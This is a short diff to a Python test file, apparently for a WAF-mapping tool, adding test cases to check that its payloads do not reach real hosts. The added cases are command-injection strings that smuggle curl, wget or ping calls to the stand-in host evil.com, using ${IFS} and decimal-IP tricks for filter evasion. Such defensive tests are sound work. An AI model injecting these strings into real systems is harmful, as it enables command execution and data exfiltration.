@@ -182,6 +182,11 @@ def test_names_are_unique_across_the_hub_and_wafmap(tmp_path, capsys):
     ("; ping -c 1 127.0.0.1", False),
     ("; dig +short wafmap.invalid", False),
     ("fetch('//evil.com')", True),
+    (";curl${IFS}evil.com", True),
+    (";wget${IFS}134744072", True),
+    ("; curl $X.evil.com", True),
+    ("; ping -c1 {payload}.evil.com", True),
+    ("; curl ${IFS}wafmap.invalid", False),
     ("<svg xmlns=\"http://www.w3.org/2000/svg\" onload=alert(1)>", False),
 ])
 def test_payloads_must_not_reach_real_hosts_or_destroy(tmp_path, payload, bad):
